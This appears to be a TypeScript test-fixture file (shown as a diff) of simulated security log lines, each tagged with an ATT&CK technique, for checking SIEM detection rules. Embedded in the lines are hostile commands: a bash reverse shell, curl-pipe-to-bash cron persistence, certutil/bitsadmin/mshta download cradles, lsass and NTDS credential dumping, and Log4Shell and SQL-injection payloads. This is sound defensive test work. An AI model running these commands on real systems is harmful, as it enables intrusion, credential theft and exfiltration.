@@ -1,0 +1,125 @@
+// The attack corpus, shared by every measurement that needs "what does a real
+// attack look like on the wire". Extracted from detection-efficacy.test.ts so
+// tools/bench-alert-multiplicity.ts measures the SAME events the efficacy gate
+// proves are detected — two numbers about one corpus, not two corpora that can
+// drift apart.
+//
+// Each line is a real-world vendor log line in the format the SIEM receives it.
+
+export interface Scenario { technique: string; desc: string; line: string }
+
+export const SCENARIOS: Scenario[] = [
+  { technique: "T1110", desc: "SSH brute force / failed password", line: "<38>Jul  2 10:15:42 web01 sshd[1234]: Failed password for root from 203.0.113.7 port 55234 ssh2" },
+  { technique: "T1110", desc: "Windows failed logon 4625", line: "<13>Jul  2 10:15:42 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: administrator Source Network Address: 198.51.100.9 Logon Type: 3" },
+  { technique: "T1078", desc: "Successful login after failures", line: "<38>Jul  2 10:16:02 web01 sshd[1240]: Accepted password for root from 203.0.113.7 port 55240 ssh2" },
+  { technique: "T1548", desc: "Sudo privilege escalation to root shell", line: "<85>Jul  2 10:17:01 web01 sudo: attacker : TTY=pts/0 ; PWD=/home/attacker ; USER=root ; COMMAND=/bin/bash" },
+  { technique: "T1003", desc: "Credential dumping — /etc/shadow read", line: "<85>Jul  2 10:17:30 web01 sudo: attacker : TTY=pts/0 ; USER=root ; COMMAND=/bin/cat /etc/shadow" },
+  { technique: "T1003", desc: "Mimikatz credential dump", line: "<13>Jul  2 10:18:00 WIN01 Sysmon: Process Create: Image: C:\\Users\\Public\\mimikatz.exe CommandLine: mimikatz.exe sekurlsa::logonpasswords User: CORP\\admin" },
+  { technique: "T1059.001", desc: "Encoded PowerShell execution", line: "<13>Jul  2 10:19:00 WIN01 Sysmon: Process Create: Image: powershell.exe CommandLine: powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAA" },
+  { technique: "T1105", desc: "certutil download cradle", line: "<13>Jul  2 10:20:00 WIN01 Sysmon: Process Create: Image: certutil.exe CommandLine: certutil.exe -urlcache -split -f http://203.0.113.7/beacon.exe C:\\Windows\\Temp\\beacon.exe" },
+  { technique: "T1021.002", desc: "PsExec lateral movement", line: "<13>Jul  2 10:21:00 DC01 Microsoft-Windows-Security-Auditing: 7045 A service was installed in the system. Service Name: PSEXESVC Service File Name: %SystemRoot%\\PSEXESVC.exe" },
+  { technique: "T1070.001", desc: "Windows event log cleared", line: "<13>Jul  2 10:22:00 DC01 Microsoft-Windows-Eventlog: 1102 The audit log was cleared. Account Name: attacker" },
+  { technique: "T1070.004", desc: "Linux log truncation / anti-forensics", line: "<85>Jul  2 10:22:30 web01 bash: attacker : COMMAND=/bin/sh -c 'truncate -s 0 /var/log/auth.log'" },
+  { technique: "T1486", desc: "Ransomware mass file rename", line: "<13>Jul  2 10:23:00 FS01 Sysmon: File created: C:\\Share\\Finance\\Q2-report.xlsx.lockbit by process C:\\Users\\Public\\enc.exe" },
+  { technique: "T1190", desc: "SQL injection in web request", line: '<14>Jul  2 10:24:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:10:24:00 +0000] "GET /search?q=1%27+UNION+SELECT+username,password+FROM+users-- HTTP/1.1" 200 4213' },
+  { technique: "T1190", desc: "Path traversal attempt", line: '<14>Jul  2 10:24:30 web01 nginx: 203.0.113.7 - - [02/Jul/2026:10:24:30 +0000] "GET /../../../../etc/passwd HTTP/1.1" 404 162' },
+  { technique: "T1059.004", desc: "Reverse shell via bash", line: "<85>Jul  2 10:25:00 web01 bash: www-data : COMMAND=/bin/bash -i >& /dev/tcp/203.0.113.7/4444 0>&1" },
+  { technique: "T1562.001", desc: "Security tooling disabled", line: "<13>Jul  2 10:26:00 WIN01 Sysmon: Process Create: CommandLine: powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true" },
+  { technique: "T1136", desc: "Suspicious account creation", line: "<13>Jul  2 10:27:00 DC01 Microsoft-Windows-Security-Auditing: 4720 A user account was created. New Account Name: svc_backup2 Creator: attacker" },
+  { technique: "T1098", desc: "Privileged group membership added", line: "<13>Jul  2 10:27:30 DC01 Microsoft-Windows-Security-Auditing: 4728 A member was added to a security-enabled global group. Group Name: Domain Admins Member: svc_backup2" },
+  { technique: "T1046", desc: "Port scan / firewall mass deny", line: "<134>Jul  2 10:28:00 fw01 kernel: IPTABLES-DENY: IN=eth0 SRC=203.0.113.7 DST=10.0.0.5 PROTO=TCP SPT=44321 DPT=445" },
+  { technique: "T1071", desc: "C2 beacon to known-bad host", line: "<14>Jul  2 10:29:00 proxy01 squid: 10.0.0.5 TCP_MISS/200 CONNECT evil-c2-domain.top:443 - HIER_DIRECT/203.0.113.7" },
+  { technique: "T1053", desc: "Scheduled task persistence", line: "<13>Jul  2 10:30:00 WIN01 Sysmon: Process Create: CommandLine: schtasks.exe /create /sc minute /mo 5 /tn Updater /tr C:\\Users\\Public\\beacon.exe" },
+  { technique: "T1055", desc: "Process injection", line: "<13>Jul  2 10:31:00 WIN01 Sysmon: CreateRemoteThread detected: Source: C:\\Users\\Public\\loader.exe Target: lsass.exe" },
+  { technique: "T1552", desc: "Cloud credential access — AWS root console login", line: '{"eventVersion":"1.08","eventSource":"signin.amazonaws.com","eventName":"ConsoleLogin","userIdentity":{"type":"Root"},"sourceIPAddress":"203.0.113.7","responseElements":{"ConsoleLogin":"Success"}}' },
+  { technique: "T1098", desc: "Cloud IAM policy attached to user", line: '{"eventVersion":"1.08","eventSource":"iam.amazonaws.com","eventName":"AttachUserPolicy","userIdentity":{"userName":"attacker"},"sourceIPAddress":"203.0.113.7","requestParameters":{"policyArn":"arn:aws:iam::aws:policy/AdministratorAccess"}}' },
+  { technique: "T1530", desc: "S3 bucket made public", line: '{"eventVersion":"1.08","eventSource":"s3.amazonaws.com","eventName":"PutBucketAcl","sourceIPAddress":"203.0.113.7","requestParameters":{"bucketName":"corp-secrets","x-amz-acl":"public-read"}}' },
+
+  // ── Batch 2 ────────────────────────────────────────────────────────────────
+  // Techniques the first 25 did not touch. Every batch added so far has exposed
+  // a genuine gap, so the set is meant to keep growing rather than stay a
+  // pass-once checklist.
+  { technique: "T1558.003", desc: "Kerberoasting — RC4 service ticket request", line: "<13>Jul  2 11:00:00 DC01 Microsoft-Windows-Security-Auditing: 4769 A Kerberos service ticket was requested. Service Name: MSSQLSvc/db01 Ticket Encryption Type: 0x17 Client Address: 10.0.0.55" },
+  { technique: "T1003.006", desc: "DCSync — directory replication request", line: "<13>Jul  2 11:01:00 DC01 Microsoft-Windows-Security-Auditing: 4662 An operation was performed on an object. Properties: Replicating Directory Changes All Account Name: attacker" },
+  { technique: "T1110.003", desc: "Password spray across many accounts", line: "<13>Jul  2 11:02:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: jdoe Source Network Address: 203.0.113.7 Logon Type: 3 Failure Reason: Unknown user name or bad password" },
+  { technique: "T1531", desc: "Account lockout (4740)", line: "<13>Jul  2 11:03:00 DC01 Microsoft-Windows-Security-Auditing: 4740 A user account was locked out. Account Name: jsmith Caller Computer Name: WKS-042" },
+  { technique: "T1543.003", desc: "Malicious service creation", line: "<13>Jul  2 11:04:00 WIN01 Microsoft-Windows-Security-Auditing: 7045 A service was installed in the system. Service Name: EvilSvc Service File Name: C:\\Users\\Public\\svc.exe Service Start Type: auto start" },
+  { technique: "T1547.001", desc: "Registry Run key persistence", line: "<13>Jul  2 11:05:00 WIN01 Sysmon: Registry value set: TargetObject: HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater Details: C:\\Users\\Public\\beacon.exe" },
+  { technique: "T1546.003", desc: "WMI event subscription persistence", line: "<13>Jul  2 11:06:00 WIN01 Sysmon: WmiEventConsumer activity detected: Name: EvilConsumer CommandLineTemplate: powershell.exe -nop -w hidden -c IEX" },
+  { technique: "T1003.001", desc: "LSASS process memory access", line: "<13>Jul  2 11:07:00 WIN01 Sysmon: Process accessed: SourceImage: C:\\Users\\Public\\dump.exe TargetImage: C:\\Windows\\System32\\lsass.exe GrantedAccess: 0x1010" },
+  { technique: "T1218.011", desc: "rundll32 living-off-the-land execution", line: "<13>Jul  2 11:08:00 WIN01 Sysmon: Process Create: CommandLine: rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";eval(new ActiveXObject(\"WScript.Shell\"))" },
+  { technique: "T1218.005", desc: "mshta remote payload execution", line: "<13>Jul  2 11:09:00 WIN01 Sysmon: Process Create: CommandLine: mshta.exe http://203.0.113.7/payload.hta" },
+  { technique: "T1490", desc: "Shadow copy deletion (ransomware precursor)", line: "<13>Jul  2 11:10:00 FS01 Sysmon: Process Create: CommandLine: vssadmin.exe delete shadows /all /quiet" },
+  { technique: "T1197", desc: "BITS job abuse for download", line: "<13>Jul  2 11:11:00 WIN01 Sysmon: Process Create: CommandLine: bitsadmin.exe /transfer evil /download http://203.0.113.7/beacon.exe C:\\Users\\Public\\b.exe" },
+  { technique: "T1053.003", desc: "Linux cron persistence", line: "<85>Jul  2 11:12:00 web01 crontab: (attacker) REPLACE (crontab file installed: * * * * * curl http://203.0.113.7/x.sh | bash)" },
+  { technique: "T1098.004", desc: "SSH authorized_keys modified", line: "<85>Jul  2 11:13:00 web01 auditd: type=PATH name=\"/home/deploy/.ssh/authorized_keys\" op=written uid=1001 comm=\"bash\"" },
+  { technique: "T1547.006", desc: "Suspicious kernel module load", line: "<85>Jul  2 11:14:00 web01 kernel: module verification failed: signature and/or required key missing - tainting kernel (rootkit.ko)" },
+  { technique: "T1505.003", desc: "Web shell uploaded to webroot", line: '<14>Jul  2 11:15:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:11:15:00 +0000] "POST /uploads/cmd.php HTTP/1.1" 200 128' },
+  { technique: "T1071.004", desc: "DNS tunneling — long TXT queries", line: "<14>Jul  2 11:16:00 dns01 named: client 10.0.0.55#53312: query: aGVsbG93b3JsZGV4ZmlsdHJhdGlvbmRhdGE.tunnel.evil.top IN TXT +" },
+  { technique: "T1048", desc: "Large outbound data transfer (exfiltration)", line: "<134>Jul  2 11:17:00 fw01 PaloAlto: TRAFFIC end 10.0.0.55 203.0.113.7 bytes_sent=8891234567 app=ssl action=allow session_end_reason=tcp-fin" },
+  { technique: "T1078.004", desc: "Azure AD risky sign-in from new country", line: '{"time":"2026-07-02T11:18:00Z","category":"SignInLogs","properties":{"userPrincipalName":"jsmith@corp.com","riskLevelDuringSignIn":"high","riskState":"atRisk","location":{"countryOrRegion":"RU"},"resultType":"0"}}' },
+  { technique: "T1114.003", desc: "O365 mailbox auto-forward rule created", line: '{"CreationTime":"2026-07-02T11:19:00","Operation":"New-InboxRule","UserId":"jsmith@corp.com","Parameters":[{"Name":"ForwardTo","Value":"attacker@evil.top"},{"Name":"DeleteMessage","Value":"True"}]}' },
+  { technique: "T1136.003", desc: "GCP service account key created", line: '{"protoPayload":{"@type":"type.googleapis.com/google.cloud.audit.AuditLog","methodName":"google.iam.admin.v1.CreateServiceAccountKey","authenticationInfo":{"principalEmail":"attacker@corp.com"},"resourceName":"projects/prod/serviceAccounts/svc-prod"}}' },
+  { technique: "T1611", desc: "Privileged container / escape attempt", line: '{"kind":"Event","verb":"create","objectRef":{"resource":"pods","namespace":"default"},"user":{"username":"system:anonymous"},"requestObject":{"spec":{"containers":[{"securityContext":{"privileged":true}}],"hostPID":true}}}' },
+  { technique: "T1621", desc: "MFA push bombing / repeated MFA denials", line: '{"time":"2026-07-02T11:21:00Z","category":"SignInLogs","properties":{"userPrincipalName":"jsmith@corp.com","resultType":"500121","resultDescription":"Authentication failed during strong authentication request - user denied MFA"}}' },
+  { technique: "T1078", desc: "Login attempt on disabled account", line: "<13>Jul  2 11:22:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: former_employee Failure Reason: Account currently disabled Source Network Address: 203.0.113.7" },
+  // ── Batch 3 ────────────────────────────────────────────────────────────────
+  // Targets rules a static self-consistency audit flagged as possibly unable to
+  // match their own logic. Real log lines are the arbiter: a rule that fires
+  // here is fine regardless of what the static pass thought.
+  { technique: "T1190", desc: "CVE exploit attempt in web request", line: '<14>Jul  2 12:00:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:00:00 +0000] "GET /cgi-bin/test.cgi HTTP/1.1" 500 0 "CVE-2021-44228 exploit attempt ${jndi:ldap://evil.top/a}"' },
+  { technique: "T1552.001", desc: "Cloud API key exposed in log output", line: "<14>Jul  2 12:01:00 app01 deploy: ERROR config dump AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY" },
+  { technique: "T1530", desc: "Database bulk data extraction", line: "<14>Jul  2 12:02:00 db01 mysqld: Query SELECT * FROM customers LIMIT 500000 rows_sent=500000 user=app@10.0.0.55 duration=42.1s" },
+  { technique: "T1110.003", desc: "Service account password spray", line: "<13>Jul  2 12:03:00 DC01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Account Name: svc_sql Failure Reason: Unknown user name or bad password Source Network Address: 203.0.113.7" },
+  { technique: "T1568.002", desc: "DGA domain lookup", line: "<14>Jul  2 12:04:00 dns01 named: client 10.0.0.55#41234: query: kjhg7f8s9d0fjq2m4nxz.com IN A + (10.0.0.53)" },
+  { technique: "T1213", desc: "PII exposed in application log", line: "<14>Jul  2 12:05:00 app01 billing: ERROR payment failed for customer ssn=123-45-6789 card=4111-1111-1111-1111 email=jsmith@corp.com" },
+  { technique: "T1071.001", desc: "Suspicious user-agent / tooling in web traffic", line: '<14>Jul  2 12:06:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:12:06:00 +0000] "GET /admin HTTP/1.1" 403 0 "-" "sqlmap/1.7#stable (https://sqlmap.org)"' },
+  { technique: "T1568.002", desc: "DGA — NXDOMAIN burst from one host", line: "<14>Jul  2 12:08:00 dns01 named: client 10.0.0.55#33221: query: qz8fnvbxlqmwrt.info IN A + (10.0.0.53) status: NXDOMAIN" },
+  { technique: "T1568.002", desc: "DGA — consonant-dense domain label", line: "<14>Jul  2 12:09:00 dns01 named: client 10.0.0.55#33222: query: xzkvbrtplmnqsd.net IN A + (10.0.0.53)" },
+  // ── Batch 4: threat-actor rules, tested on ARTIFACTS not attribution ───────
+  // These rules previously hunted for the actor's NAME ("APT29.*detect",
+  // "volt.*typhoon.*TTP") — text no host or cloud log ever contains. Each
+  // scenario below is the telemetry the actor actually leaves behind.
+  { technique: "T1071.001", desc: "Cobalt Strike default named pipe", line: "<13>Jul  2 13:00:00 WIN01 Sysmon: Pipe Created: PipeName: \\\\.\\pipe\\msagent_7f Image: C:\\Windows\\Temp\\svchost.exe" },
+  { technique: "T1090", desc: "Volt Typhoon netsh port proxy (LOLBin)", line: "<13>Jul  2 13:01:00 WIN01 Sysmon: Process Create: CommandLine: netsh interface portproxy add v4tov4 listenport=9999 connectaddress=10.0.0.5 connectport=3389" },
+  { technique: "T1003.003", desc: "NTDS.dit extraction via ntdsutil IFM", line: "<13>Jul  2 13:02:00 DC01 Sysmon: Process Create: CommandLine: ntdsutil.exe \"ac i ntds\" ifm \"create full C:\\Windows\\Temp\\x\" q q" },
+  { technique: "T1195.002", desc: "SUNBURST/SolarWinds backdoor beacon", line: "<14>Jul  2 13:03:00 proxy01 squid: 10.0.0.55 TCP_MISS/200 CONNECT 3mu76044hgf7shjf.appsync-api.us-east-1.avsvmcloud.com:443 - HIER_DIRECT" },
+  { technique: "T1621", desc: "Scattered Spider MFA fatigue denial", line: '{"time":"2026-07-02T13:04:00Z","category":"SignInLogs","properties":{"userPrincipalName":"helpdesk@corp.com","resultType":"500121","resultDescription":"Authentication failed during strong authentication request"}}' },
+  { technique: "T1219", desc: "Remote-access tool dropped by intruder", line: "<13>Jul  2 13:05:00 WIN01 Sysmon: Process Create: CommandLine: C:\\Users\\Public\\AnyDesk.exe --install C:\\ProgramData\\AnyDesk --silent" },
+  { technique: "T1587.001", desc: "APT41 ShadowPad detected by EDR", line: "<13>Jul  2 13:06:00 WIN01 Defender: Threat detected: Backdoor:Win32/ShadowPad.A file: C:\\ProgramData\\log.dll action: quarantined" },
+  // ── Batch 5: critical rules the full-library probe audit proved cannot fire ─
+  { technique: "T1490", desc: "vssadmin.exe shadow delete (ransomware precursor)", line: "<13>Jul  2 14:00:00 FS01 Sysmon: Process Create: Image: C:\\Windows\\System32\\vssadmin.exe CommandLine: vssadmin.exe delete shadows /all /quiet" },
+  { technique: "T1003.008", desc: "/etc/shadow accessed (auditd SYSCALL)", line: '<86>Jul  2 14:01:00 srv01 audispd: type=SYSCALL msg=audit(1754062307.552:88901): arch=c000003e syscall=257 success=yes exe="/usr/bin/vim" name="/etc/shadow" nametype=NORMAL' },
+  { technique: "T1134.005", desc: "SID History added (Windows 4765)", line: "<13>Jul  2 14:02:00 DC01 Microsoft-Windows-Security-Auditing: 4765 SID History was added to an account. Target Account Name: svc_bkp Source Account Name: attacker" },
+  { technique: "T1558.001", desc: "Golden ticket — krbtgt RC4 TGT", line: "<13>Jul  2 14:03:00 DC01 Microsoft-Windows-Security-Auditing: 4768 A Kerberos authentication ticket (TGT) was requested. Account Name: krbtgt Ticket Encryption Type: 0x17" },
+  { technique: "T1003.001", desc: "procdump against lsass", line: "<13>Jul  2 14:04:00 WIN01 Sysmon: Process Create: CommandLine: procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\l.dmp" },
+  { technique: "T1606.002", desc: "Golden SAML — ADFS token-signing cert export", line: "<13>Jul  2 14:05:00 ADFS01 Sysmon: Process Create: CommandLine: powershell.exe Export-PfxCertificate -Cert cert:\\LocalMachine\\My\\ADFS-TokenSigning -FilePath C:\\t.pfx" },
+  { technique: "T1490", desc: "Immutable backup / object-lock bypass", line: '{"eventVersion":"1.08","eventSource":"s3.amazonaws.com","eventName":"DeleteObjectVersion","additionalEventData":{"x-amz-bypass-governance-retention":"true"},"userIdentity":{"userName":"attacker"}}' },
+  { technique: "T1098", desc: "Linux root-UID account added", line: "<85>Jul  2 14:07:00 web01 useradd: new user: name=backdoor, UID=0, GID=0, home=/root, shell=/bin/bash" },
+  // ── Batch 6: lateral movement / exfiltration rules proved dead by the audit ─
+  { technique: "T1021.002", desc: "PsExec service install (PSEXESVC)", line: "<13>Jul  2 15:00:00 WIN01 Microsoft-Windows-Security-Auditing: 7045 A service was installed in the system. Service Name: PSEXESVC Service File Name: %SystemRoot%\\PSEXESVC.exe" },
+  { technique: "T1048", desc: "Multi-GB outbound transfer (firewall bytes)", line: "<134>Jul  2 15:01:00 fw01 PaloAlto: TRAFFIC end 10.0.0.55 203.0.113.7 bytes_sent=8891234567 app=ssl action=allow" },
+  { technique: "T1071.004", desc: "DNS tunneling — long encoded TXT label", line: "<14>Jul  2 15:02:00 dns01 named: client 10.0.0.55#53312: query: aGVsbG93b3JsZGV4ZmlsdHJhdGlvbmRhdGFibG9i.tunnel.evil.top IN TXT +" },
+  { technique: "T1110.001", desc: "RDP brute force (4625, Logon Type 10)", line: "<13>Jul  2 15:03:00 SRV01 Microsoft-Windows-Security-Auditing: 4625 An account failed to log on. Logon Type: 10 Account Name: administrator Source Network Address: 203.0.113.7 Failure Reason: Unknown user name or bad password" },
+  { technique: "T1553.004", desc: "TLS certificate verification failure", line: "<14>Jul  2 15:04:00 proxy01 squid: sslhandshake: peer certificate verify failed: unable to get local issuer certificate depth=1 CN=evil-ca" },
+  { technique: "T1048.003", desc: "Bulk FTP upload of database dump", line: '<14>Jul  2 15:05:00 ftp01 vsftpd: [attacker] OK UPLOAD: Client "203.0.113.7", "/backup/customers.sql.gz", 8891234567 bytes, 12.4Mbyte/sec' },
+  { technique: "T1552.001", desc: "AWS key committed to git repository", line: "<14>Jul  2 15:06:00 git01 gitlab: push to refs/heads/main by jsmith commit 8ab12f added .env containing AKIAIOSFODNN7EXAMPLE" },
+  // ── Batch 7: defense-evasion / data-access rules proved dead by the audit ───
+  { technique: "T1562.001", desc: "Defender service stopped via sc.exe", line: "<13>Jul  2 16:00:00 WIN01 Sysmon: Process Create: CommandLine: sc.exe stop WinDefend" },
+  { technique: "T1562.004", desc: "Windows firewall disabled (modern netsh)", line: "<13>Jul  2 16:01:00 WIN01 Sysmon: Process Create: CommandLine: netsh advfirewall set allprofiles state off" },
+  { technique: "T1562.001", desc: "auditd stopped (systemd wording)", line: "<85>Jul  2 16:02:00 web01 systemd[1]: Stopping Security Auditing Service... auditd.service: Deactivated successfully." },
+  { technique: "T1190", desc: "Path traversal to /etc/passwd (no extension)", line: '<14>Jul  2 16:03:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:16:03:00 +0000] "GET /../../../../etc/passwd HTTP/1.1" 404 162' },
+  { technique: "T1562.007", desc: "Security group opened to 0.0.0.0/0", line: '{"eventVersion":"1.08","eventSource":"ec2.amazonaws.com","eventName":"AuthorizeSecurityGroupIngress","requestParameters":{"cidrIp":"0.0.0.0/0","fromPort":22,"toPort":22}}' },
+  { technique: "T1213", desc: "Bulk PHI query against patient records", line: "<14>Jul  2 16:04:00 db01 mysqld: Query SELECT * FROM patient_records WHERE 1=1 rows_sent=48213 user=svc_report@10.0.0.9" },
+  { technique: "T1213", desc: "Bulk cardholder data export", line: "<14>Jul  2 16:05:00 db01 mysqld: Query SELECT pan, cvv FROM payments LIMIT 100000 rows_sent=100000 user=app@10.0.0.55" },
+  { technique: "T1562.001", desc: "Privileged session recording terminated", line: "<14>Jul  2 16:06:00 psm01 CyberArk: PSM session recording terminated by user admin for session 88213 reason=manual_stop" },
+  // ── Batch 8: AiTM / supply-chain / fraud rules proved dead by the audit ─────
+  { technique: "T1550.002", desc: "Pass-the-Hash via crackmapexec -H", line: "<13>Jul  2 17:00:00 WIN01 Sysmon: Process Create: CommandLine: crackmapexec smb 10.0.0.0/24 -u administrator -H aad3b435b51404eeaad3b435b51404ee" },
+  { technique: "T1557.002", desc: "ARP cache poisoning (kernel neighbour)", line: "<85>Jul  2 17:01:00 web01 kernel: neighbour: arp_cache: 10.0.0.1 moved from 00:1a:2b:3c:4d:5e to de:ad:be:ef:00:01 on eth0" },
+  { technique: "T1557.003", desc: "DNS response from unexpected source", line: "<14>Jul  2 17:02:00 dns01 named[812]: client 10.0.0.5#53: query response from unexpected source 203.0.113.7#53 for corp.example.com" },
+  { technique: "T1195.002", desc: "Container image with critical CVE deployed", line: "<14>Jul  2 17:03:00 ci01 trivy: registry.corp/app:1.4.2 total=42 CRITICAL=3 HIGH=11 CVE-2021-44228 severity=CRITICAL" },
+  { technique: "T1657", desc: "Wire transfer to new beneficiary (BEC)", line: "<14>Jul  2 17:04:00 fin01 banking: WIRE_APPROVE txn=884213 amount=248000.00 currency=USD beneficiary_id=NEW-99213 approver=jsmith" },
+  { technique: "T1499", desc: "Application DoS / resource exhaustion", line: "<11>Jul  2 12:07:00 app01 kernel: TCP: out of memory -- consider tuning tcp_mem; possible SYN flooding on port 443. Sending cookies." },
+
+  { technique: "T1556", desc: "VPN brute force / repeated auth failure", line: "<38>Jul  2 11:23:00 vpn01 openvpn: AUTH_FAILED user=contractor from 203.0.113.7:44210 reason=bad_password" },
+];
